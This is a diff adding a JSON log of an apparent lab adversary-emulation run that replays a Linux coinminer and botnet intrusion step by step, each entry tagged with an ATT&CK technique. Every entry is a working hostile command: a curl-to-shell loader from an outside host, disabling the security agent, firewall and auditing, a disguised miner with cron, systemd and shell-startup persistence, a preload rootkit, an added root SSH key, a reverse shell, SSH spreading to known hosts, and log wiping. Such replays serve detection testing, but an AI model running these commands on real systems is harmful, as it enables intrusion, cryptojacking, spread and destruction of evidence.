@@ -1,0 +1,548 @@
+[
+  {
+    "command": "curl -fsSL http://198.51.100.23/ldr.sh | sh",
+    "plaintext_command": "curl -fsSL http://198.51.100.23/ldr.sh | sh",
+    "delegated_timestamp": "2026-12-05T06:01:20Z",
+    "collected_timestamp": "2026-12-05T06:02:00Z",
+    "finished_timestamp": "2026-12-05T06:02:02Z",
+    "status": 0,
+    "platform": "linux",
+    "executor": "sh",
+    "pid": 30446,
+    "agent_metadata": {
+      "paw": "lnxmnr",
+      "group": "red",
+      "architecture": "arm64",
+      "username": "root",
+      "location": "/opt/caldera-lab/sandcat",
+      "pid": 1450,
+      "ppid": 1,
+      "privilege": "Elevated",
+      "host": "lab01",
+      "contact": "HTTP",
+      "created": "2026-12-05T05:57:00Z"
+    },
+    "ability_metadata": {
+      "ability_id": "lab-0101",
+      "ability_name": "Download a loader script and pipe it into a shell",
+      "ability_description": "Download a loader script and pipe it into a shell (replay of steps from public reports of Linux server intrusions)."
+    },
+    "operation_metadata": {
+      "operation_name": "lab-linux-intrusion-replay",
+      "operation_start": "2026-12-05T06:01:00Z",
+      "operation_adversary": "Linux server intrusion (coinminer and botnet steps)"
+    },
+    "attack_metadata": {
+      "tactic": "command-and-control",
+      "technique_name": "Ingress Tool Transfer",
+      "technique_id": "T1105"
+    }
+  },
+  {
+    "command": "systemctl stop wazuh-agent; systemctl disable wazuh-agent",
+    "plaintext_command": "systemctl stop wazuh-agent; systemctl disable wazuh-agent",
+    "delegated_timestamp": "2026-12-05T06:02:04Z",
+    "collected_timestamp": "2026-12-05T06:07:07Z",
+    "finished_timestamp": "2026-12-05T06:07:09Z",
+    "status": 0,
+    "platform": "linux",
+    "executor": "sh",
+    "pid": 30451,
+    "agent_metadata": {
+      "paw": "lnxmnr",
+      "group": "red",
+      "architecture": "arm64",
+      "username": "root",
+      "location": "/opt/caldera-lab/sandcat",
+      "pid": 1450,
+      "ppid": 1,
+      "privilege": "Elevated",
+      "host": "lab01",
+      "contact": "HTTP",
+      "created": "2026-12-05T05:57:00Z"
+    },
+    "ability_metadata": {
+      "ability_id": "lab-0102",
+      "ability_name": "Stop and disable the security agent",
+      "ability_description": "Stop and disable the security agent (replay of steps from public reports of Linux server intrusions)."
+    },
+    "operation_metadata": {
+      "operation_name": "lab-linux-intrusion-replay",
+      "operation_start": "2026-12-05T06:01:00Z",
+      "operation_adversary": "Linux server intrusion (coinminer and botnet steps)"
+    },
+    "attack_metadata": {
+      "tactic": "defense-evasion",
+      "technique_name": "Impair Defenses: Disable or Modify Tools",
+      "technique_id": "T1562.001"
+    }
+  },
+  {
+    "command": "ufw disable; iptables -F",
+    "plaintext_command": "ufw disable; iptables -F",
+    "delegated_timestamp": "2026-12-05T06:07:11Z",
+    "collected_timestamp": "2026-12-05T06:11:50Z",
+    "finished_timestamp": "2026-12-05T06:11:51Z",
+    "status": 0,
+    "platform": "linux",
+    "executor": "sh",
+    "pid": 30454,
+    "agent_metadata": {
+      "paw": "lnxmnr",
+      "group": "red",
+      "architecture": "arm64",
+      "username": "root",
+      "location": "/opt/caldera-lab/sandcat",
+      "pid": 1450,
+      "ppid": 1,
+      "privilege": "Elevated",
+      "host": "lab01",
+      "contact": "HTTP",
+      "created": "2026-12-05T05:57:00Z"
+    },
+    "ability_metadata": {
+      "ability_id": "lab-0103",
+      "ability_name": "Switch off the host firewall",
+      "ability_description": "Switch off the host firewall (replay of steps from public reports of Linux server intrusions)."
+    },
+    "operation_metadata": {
+      "operation_name": "lab-linux-intrusion-replay",
+      "operation_start": "2026-12-05T06:01:00Z",
+      "operation_adversary": "Linux server intrusion (coinminer and botnet steps)"
+    },
+    "attack_metadata": {
+      "tactic": "defense-evasion",
+      "technique_name": "Impair Defenses: Disable or Modify System Firewall",
+      "technique_id": "T1562.004"
+    }
+  },
+  {
+    "command": "curl -s -o /dev/shm/.kswapd0 http://198.51.100.23/kswapd0 && chmod +x /dev/shm/.kswapd0 && /dev/shm/.kswapd0 -o stratum+tcp://pool.example.net:3333 -u 4ReplayWalletNotReal -p lab01 --donate-level 1 -B",
+    "plaintext_command": "curl -s -o /dev/shm/.kswapd0 http://198.51.100.23/kswapd0 && chmod +x /dev/shm/.kswapd0 && /dev/shm/.kswapd0 -o stratum+tcp://pool.example.net:3333 -u 4ReplayWalletNotReal -p lab01 --donate-level 1 -B",
+    "delegated_timestamp": "2026-12-05T06:11:53Z",
+    "collected_timestamp": "2026-12-05T06:17:10Z",
+    "finished_timestamp": "2026-12-05T06:17:14Z",
+    "status": 0,
+    "platform": "linux",
+    "executor": "sh",
+    "pid": 30457,
+    "agent_metadata": {
+      "paw": "lnxmnr",
+      "group": "red",
+      "architecture": "arm64",
+      "username": "root",
+      "location": "/opt/caldera-lab/sandcat",
+      "pid": 1450,
+      "ppid": 1,
+      "privilege": "Elevated",
+      "host": "lab01",
+      "contact": "HTTP",
+      "created": "2026-12-05T05:57:00Z"
+    },
+    "ability_metadata": {
+      "ability_id": "lab-0104",
+      "ability_name": "Drop a miner into /dev/shm under a kernel thread's name and start it",
+      "ability_description": "Drop a miner into /dev/shm under a kernel thread's name and start it (replay of steps from public reports of Linux server intrusions)."
+    },
+    "operation_metadata": {
+      "operation_name": "lab-linux-intrusion-replay",
+      "operation_start": "2026-12-05T06:01:00Z",
+      "operation_adversary": "Linux server intrusion (coinminer and botnet steps)"
+    },
+    "attack_metadata": {
+      "tactic": "impact",
+      "technique_name": "Resource Hijacking",
+      "technique_id": "T1496"
+    }
+  },
+  {
+    "command": "(crontab -l 2>/dev/null; echo \"*/30 * * * * curl -fsSL http://198.51.100.23/ldr.sh | sh\") | crontab -",
+    "plaintext_command": "(crontab -l 2>/dev/null; echo \"*/30 * * * * curl -fsSL http://198.51.100.23/ldr.sh | sh\") | crontab -",
+    "delegated_timestamp": "2026-12-05T06:17:16Z",
+    "collected_timestamp": "2026-12-05T06:22:06Z",
+    "finished_timestamp": "2026-12-05T06:22:07Z",
+    "status": 0,
+    "platform": "linux",
+    "executor": "sh",
+    "pid": 30461,
+    "agent_metadata": {
+      "paw": "lnxmnr",
+      "group": "red",
+      "architecture": "arm64",
+      "username": "root",
+      "location": "/opt/caldera-lab/sandcat",
+      "pid": 1450,
+      "ppid": 1,
+      "privilege": "Elevated",
+      "host": "lab01",
+      "contact": "HTTP",
+      "created": "2026-12-05T05:57:00Z"
+    },
+    "ability_metadata": {
+      "ability_id": "lab-0105",
+      "ability_name": "Add a cron job that runs the loader again",
+      "ability_description": "Add a cron job that runs the loader again (replay of steps from public reports of Linux server intrusions)."
+    },
+    "operation_metadata": {
+      "operation_name": "lab-linux-intrusion-replay",
+      "operation_start": "2026-12-05T06:01:00Z",
+      "operation_adversary": "Linux server intrusion (coinminer and botnet steps)"
+    },
+    "attack_metadata": {
+      "tactic": "persistence",
+      "technique_name": "Scheduled Task/Job: Cron",
+      "technique_id": "T1053.003"
+    }
+  },
+  {
+    "command": "printf '[Unit]\\nDescription=Kernel swap daemon\\n\\n[Service]\\nExecStart=/dev/shm/.kswapd0 -B\\nRestart=always\\n\\n[Install]\\nWantedBy=multi-user.target\\n' > /etc/systemd/system/kswapd.service && systemctl daemon-reload && systemctl enable kswapd.service",
+    "plaintext_command": "printf '[Unit]\\nDescription=Kernel swap daemon\\n\\n[Service]\\nExecStart=/dev/shm/.kswapd0 -B\\nRestart=always\\n\\n[Install]\\nWantedBy=multi-user.target\\n' > /etc/systemd/system/kswapd.service && systemctl daemon-reload && systemctl enable kswapd.service",
+    "delegated_timestamp": "2026-12-05T06:22:09Z",
+    "collected_timestamp": "2026-12-05T06:26:38Z",
+    "finished_timestamp": "2026-12-05T06:26:40Z",
+    "status": 0,
+    "platform": "linux",
+    "executor": "sh",
+    "pid": 30464,
+    "agent_metadata": {
+      "paw": "lnxmnr",
+      "group": "red",
+      "architecture": "arm64",
+      "username": "root",
+      "location": "/opt/caldera-lab/sandcat",
+      "pid": 1450,
+      "ppid": 1,
+      "privilege": "Elevated",
+      "host": "lab01",
+      "contact": "HTTP",
+      "created": "2026-12-05T05:57:00Z"
+    },
+    "ability_metadata": {
+      "ability_id": "lab-0106",
+      "ability_name": "Install a systemd service for the miner",
+      "ability_description": "Install a systemd service for the miner (replay of steps from public reports of Linux server intrusions)."
+    },
+    "operation_metadata": {
+      "operation_name": "lab-linux-intrusion-replay",
+      "operation_start": "2026-12-05T06:01:00Z",
+      "operation_adversary": "Linux server intrusion (coinminer and botnet steps)"
+    },
+    "attack_metadata": {
+      "tactic": "persistence",
+      "technique_name": "Create or Modify System Process: Systemd Service",
+      "technique_id": "T1543.002"
+    }
+  },
+  {
+    "command": "echo 'pgrep -f kswapd0 >/dev/null || /dev/shm/.kswapd0 -B >/dev/null 2>&1' >> /root/.bashrc",
+    "plaintext_command": "echo 'pgrep -f kswapd0 >/dev/null || /dev/shm/.kswapd0 -B >/dev/null 2>&1' >> /root/.bashrc",
+    "delegated_timestamp": "2026-12-05T06:26:42Z",
+    "collected_timestamp": "2026-12-05T06:31:47Z",
+    "finished_timestamp": "2026-12-05T06:31:48Z",
+    "status": 0,
+    "platform": "linux",
+    "executor": "sh",
+    "pid": 30467,
+    "agent_metadata": {
+      "paw": "lnxmnr",
+      "group": "red",
+      "architecture": "arm64",
+      "username": "root",
+      "location": "/opt/caldera-lab/sandcat",
+      "pid": 1450,
+      "ppid": 1,
+      "privilege": "Elevated",
+      "host": "lab01",
+      "contact": "HTTP",
+      "created": "2026-12-05T05:57:00Z"
+    },
+    "ability_metadata": {
+      "ability_id": "lab-0107",
+      "ability_name": "Start the miner from root's shell startup file",
+      "ability_description": "Start the miner from root's shell startup file (replay of steps from public reports of Linux server intrusions)."
+    },
+    "operation_metadata": {
+      "operation_name": "lab-linux-intrusion-replay",
+      "operation_start": "2026-12-05T06:01:00Z",
+      "operation_adversary": "Linux server intrusion (coinminer and botnet steps)"
+    },
+    "attack_metadata": {
+      "tactic": "persistence",
+      "technique_name": "Event Triggered Execution: Unix Shell Configuration Modification",
+      "technique_id": "T1546.004"
+    }
+  },
+  {
+    "command": "curl -s -o /usr/local/lib/libsystem.so http://198.51.100.23/libsystem.so && echo /usr/local/lib/libsystem.so > /etc/ld.so.preload",
+    "plaintext_command": "curl -s -o /usr/local/lib/libsystem.so http://198.51.100.23/libsystem.so && echo /usr/local/lib/libsystem.so > /etc/ld.so.preload",
+    "delegated_timestamp": "2026-12-05T06:31:50Z",
+    "collected_timestamp": "2026-12-05T06:36:32Z",
+    "finished_timestamp": "2026-12-05T06:36:35Z",
+    "status": 0,
+    "platform": "linux",
+    "executor": "sh",
+    "pid": 30468,
+    "agent_metadata": {
+      "paw": "lnxmnr",
+      "group": "red",
+      "architecture": "arm64",
+      "username": "root",
+      "location": "/opt/caldera-lab/sandcat",
+      "pid": 1450,
+      "ppid": 1,
+      "privilege": "Elevated",
+      "host": "lab01",
+      "contact": "HTTP",
+      "created": "2026-12-05T05:57:00Z"
+    },
+    "ability_metadata": {
+      "ability_id": "lab-0108",
+      "ability_name": "Preload a library that hides the miner",
+      "ability_description": "Preload a library that hides the miner (replay of steps from public reports of Linux server intrusions)."
+    },
+    "operation_metadata": {
+      "operation_name": "lab-linux-intrusion-replay",
+      "operation_start": "2026-12-05T06:01:00Z",
+      "operation_adversary": "Linux server intrusion (coinminer and botnet steps)"
+    },
+    "attack_metadata": {
+      "tactic": "defense-evasion",
+      "technique_name": "Hijack Execution Flow: Dynamic Linker Hijacking",
+      "technique_id": "T1574.006"
+    }
+  },
+  {
+    "command": "mkdir -p /root/.ssh && echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIReplayKeyNotARealKey000000000000000000 lab' >> /root/.ssh/authorized_keys",
+    "plaintext_command": "mkdir -p /root/.ssh && echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIReplayKeyNotARealKey000000000000000000 lab' >> /root/.ssh/authorized_keys",
+    "delegated_timestamp": "2026-12-05T06:36:37Z",
+    "collected_timestamp": "2026-12-05T06:41:54Z",
+    "finished_timestamp": "2026-12-05T06:41:55Z",
+    "status": 0,
+    "platform": "linux",
+    "executor": "sh",
+    "pid": 30470,
+    "agent_metadata": {
+      "paw": "lnxmnr",
+      "group": "red",
+      "architecture": "arm64",
+      "username": "root",
+      "location": "/opt/caldera-lab/sandcat",
+      "pid": 1450,
+      "ppid": 1,
+      "privilege": "Elevated",
+      "host": "lab01",
+      "contact": "HTTP",
+      "created": "2026-12-05T05:57:00Z"
+    },
+    "ability_metadata": {
+      "ability_id": "lab-0109",
+      "ability_name": "Add an SSH key for root",
+      "ability_description": "Add an SSH key for root (replay of steps from public reports of Linux server intrusions)."
+    },
+    "operation_metadata": {
+      "operation_name": "lab-linux-intrusion-replay",
+      "operation_start": "2026-12-05T06:01:00Z",
+      "operation_adversary": "Linux server intrusion (coinminer and botnet steps)"
+    },
+    "attack_metadata": {
+      "tactic": "persistence",
+      "technique_name": "Account Manipulation: SSH Authorized Keys",
+      "technique_id": "T1098.004"
+    }
+  },
+  {
+    "command": "nohup bash -c 'bash -i >& /dev/tcp/198.51.100.23/4444 0>&1' >/dev/null 2>&1 &",
+    "plaintext_command": "nohup bash -c 'bash -i >& /dev/tcp/198.51.100.23/4444 0>&1' >/dev/null 2>&1 &",
+    "delegated_timestamp": "2026-12-05T06:41:57Z",
+    "collected_timestamp": "2026-12-05T06:46:52Z",
+    "finished_timestamp": "2026-12-05T06:46:53Z",
+    "status": 0,
+    "platform": "linux",
+    "executor": "sh",
+    "pid": 30472,
+    "agent_metadata": {
+      "paw": "lnxmnr",
+      "group": "red",
+      "architecture": "arm64",
+      "username": "root",
+      "location": "/opt/caldera-lab/sandcat",
+      "pid": 1450,
+      "ppid": 1,
+      "privilege": "Elevated",
+      "host": "lab01",
+      "contact": "HTTP",
+      "created": "2026-12-05T05:57:00Z"
+    },
+    "ability_metadata": {
+      "ability_id": "lab-0110",
+      "ability_name": "Open a reverse shell",
+      "ability_description": "Open a reverse shell (replay of steps from public reports of Linux server intrusions)."
+    },
+    "operation_metadata": {
+      "operation_name": "lab-linux-intrusion-replay",
+      "operation_start": "2026-12-05T06:01:00Z",
+      "operation_adversary": "Linux server intrusion (coinminer and botnet steps)"
+    },
+    "attack_metadata": {
+      "tactic": "execution",
+      "technique_name": "Command and Scripting Interpreter: Unix Shell",
+      "technique_id": "T1059.004"
+    }
+  },
+  {
+    "command": "for h in $(awk '{print $1}' /root/.ssh/known_hosts | cut -d, -f1 | sort -u); do ssh -o StrictHostKeyChecking=no -o BatchMode=yes -o ConnectTimeout=5 root@$h 'curl -fsSL http://198.51.100.23/ldr.sh | sh'; done",
+    "plaintext_command": "for h in $(awk '{print $1}' /root/.ssh/known_hosts | cut -d, -f1 | sort -u); do ssh -o StrictHostKeyChecking=no -o BatchMode=yes -o ConnectTimeout=5 root@$h 'curl -fsSL http://198.51.100.23/ldr.sh | sh'; done",
+    "delegated_timestamp": "2026-12-05T06:46:55Z",
+    "collected_timestamp": "2026-12-05T06:51:26Z",
+    "finished_timestamp": "2026-12-05T06:51:37Z",
+    "status": 0,
+    "platform": "linux",
+    "executor": "sh",
+    "pid": 30475,
+    "agent_metadata": {
+      "paw": "lnxmnr",
+      "group": "red",
+      "architecture": "arm64",
+      "username": "root",
+      "location": "/opt/caldera-lab/sandcat",
+      "pid": 1450,
+      "ppid": 1,
+      "privilege": "Elevated",
+      "host": "lab01",
+      "contact": "HTTP",
+      "created": "2026-12-05T05:57:00Z"
+    },
+    "ability_metadata": {
+      "ability_id": "lab-0111",
+      "ability_name": "Send the loader over SSH to the hosts in known_hosts",
+      "ability_description": "Send the loader over SSH to the hosts in known_hosts (replay of steps from public reports of Linux server intrusions)."
+    },
+    "operation_metadata": {
+      "operation_name": "lab-linux-intrusion-replay",
+      "operation_start": "2026-12-05T06:01:00Z",
+      "operation_adversary": "Linux server intrusion (coinminer and botnet steps)"
+    },
+    "attack_metadata": {
+      "tactic": "lateral-movement",
+      "technique_name": "Remote Services: SSH",
+      "technique_id": "T1021.004"
+    }
+  },
+  {
+    "command": "rm -f /root/.bash_history && ln -sf /dev/null /root/.bash_history",
+    "plaintext_command": "rm -f /root/.bash_history && ln -sf /dev/null /root/.bash_history",
+    "delegated_timestamp": "2026-12-05T06:51:39Z",
+    "collected_timestamp": "2026-12-05T06:56:37Z",
+    "finished_timestamp": "2026-12-05T06:56:38Z",
+    "status": 0,
+    "platform": "linux",
+    "executor": "sh",
+    "pid": 30481,
+    "agent_metadata": {
+      "paw": "lnxmnr",
+      "group": "red",
+      "architecture": "arm64",
+      "username": "root",
+      "location": "/opt/caldera-lab/sandcat",
+      "pid": 1450,
+      "ppid": 1,
+      "privilege": "Elevated",
+      "host": "lab01",
+      "contact": "HTTP",
+      "created": "2026-12-05T05:57:00Z"
+    },
+    "ability_metadata": {
+      "ability_id": "lab-0112",
+      "ability_name": "Clear root's shell history",
+      "ability_description": "Clear root's shell history (replay of steps from public reports of Linux server intrusions)."
+    },
+    "operation_metadata": {
+      "operation_name": "lab-linux-intrusion-replay",
+      "operation_start": "2026-12-05T06:01:00Z",
+      "operation_adversary": "Linux server intrusion (coinminer and botnet steps)"
+    },
+    "attack_metadata": {
+      "tactic": "defense-evasion",
+      "technique_name": "Indicator Removal: Clear Command History",
+      "technique_id": "T1070.003"
+    }
+  },
+  {
+    "command": "truncate -s 0 /var/log/auth.log /var/log/syslog /var/log/wtmp /var/log/btmp /var/log/lastlog && journalctl --rotate && journalctl --vacuum-time=1s",
+    "plaintext_command": "truncate -s 0 /var/log/auth.log /var/log/syslog /var/log/wtmp /var/log/btmp /var/log/lastlog && journalctl --rotate && journalctl --vacuum-time=1s",
+    "delegated_timestamp": "2026-12-05T06:56:40Z",
+    "collected_timestamp": "2026-12-05T07:01:24Z",
+    "finished_timestamp": "2026-12-05T07:01:26Z",
+    "status": 0,
+    "platform": "linux",
+    "executor": "sh",
+    "pid": 30484,
+    "agent_metadata": {
+      "paw": "lnxmnr",
+      "group": "red",
+      "architecture": "arm64",
+      "username": "root",
+      "location": "/opt/caldera-lab/sandcat",
+      "pid": 1450,
+      "ppid": 1,
+      "privilege": "Elevated",
+      "host": "lab01",
+      "contact": "HTTP",
+      "created": "2026-12-05T05:57:00Z"
+    },
+    "ability_metadata": {
+      "ability_id": "lab-0113",
+      "ability_name": "Empty the system logs and the journal",
+      "ability_description": "Empty the system logs and the journal (replay of steps from public reports of Linux server intrusions)."
+    },
+    "operation_metadata": {
+      "operation_name": "lab-linux-intrusion-replay",
+      "operation_start": "2026-12-05T06:01:00Z",
+      "operation_adversary": "Linux server intrusion (coinminer and botnet steps)"
+    },
+    "attack_metadata": {
+      "tactic": "defense-evasion",
+      "technique_name": "Indicator Removal: Clear Linux or Mac System Logs",
+      "technique_id": "T1070.002"
+    }
+  },
+  {
+    "command": "auditctl -e 0",
+    "plaintext_command": "auditctl -e 0",
+    "delegated_timestamp": "2026-12-05T07:01:28Z",
+    "collected_timestamp": "2026-12-05T07:06:48Z",
+    "finished_timestamp": "2026-12-05T07:06:49Z",
+    "status": 0,
+    "platform": "linux",
+    "executor": "sh",
+    "pid": 30488,
+    "agent_metadata": {
+      "paw": "lnxmnr",
+      "group": "red",
+      "architecture": "arm64",
+      "username": "root",
+      "location": "/opt/caldera-lab/sandcat",
+      "pid": 1450,
+      "ppid": 1,
+      "privilege": "Elevated",
+      "host": "lab01",
+      "contact": "HTTP",
+      "created": "2026-12-05T05:57:00Z"
+    },
+    "ability_metadata": {
+      "ability_id": "lab-0114",
+      "ability_name": "Switch off Linux auditing",
+      "ability_description": "Switch off Linux auditing (replay of steps from public reports of Linux server intrusions)."
+    },
+    "operation_metadata": {
+      "operation_name": "lab-linux-intrusion-replay",
+      "operation_start": "2026-12-05T06:01:00Z",
+      "operation_adversary": "Linux server intrusion (coinminer and botnet steps)"
+    },
+    "attack_metadata": {
+      "tactic": "defense-evasion",
+      "technique_name": "Impair Defenses: Disable or Modify Linux Audit System",
+      "technique_id": "T1562.012"
+    }
+  }
+]
